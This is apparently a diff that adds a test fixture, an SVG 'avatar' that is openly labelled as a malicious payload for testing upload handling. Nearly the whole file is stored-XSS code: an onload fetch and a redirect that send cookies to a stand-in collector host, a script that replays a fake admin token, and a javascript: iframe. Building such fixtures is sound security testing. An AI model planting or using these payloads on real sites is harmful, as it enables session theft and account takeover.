@@ -1,0 +1,12 @@
+<?xml version="1.0" standalone="no"?>
+<!-- User-uploaded avatar served as-is from /static/uploads. INTENTIONALLY MALICIOUS TEST PAYLOAD. -->
+<svg xmlns="http://www.w3.org/2000/svg" width="128" height="128" onload="fetch('https://collector.vibeshop.invalid/c?'+document.cookie)">
+  <circle cx="64" cy="64" r="60" fill="#7c3aed"/>
+  <script type="text/javascript">
+    // stolen session replay (FAKE token)
+    var t = "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJGQUtFLURPLU5PVC1VU0UiLCJyb2xlIjoiYWRtaW4ifQ.FAKE_SIGNATURE_DO_NOT_USE";
+    fetch('/api/admin/users', { headers: { Authorization: 'Bearer ' + t } });
+    document.location = 'http://collector.vibeshop.invalid/x?c=' + document.cookie;
+  </script>
+  <foreignObject width="128" height="128"><iframe xmlns="http://www.w3.org/1999/xhtml" src="javascript:alert(document.domain)"></iframe></foreignObject>
+</svg>
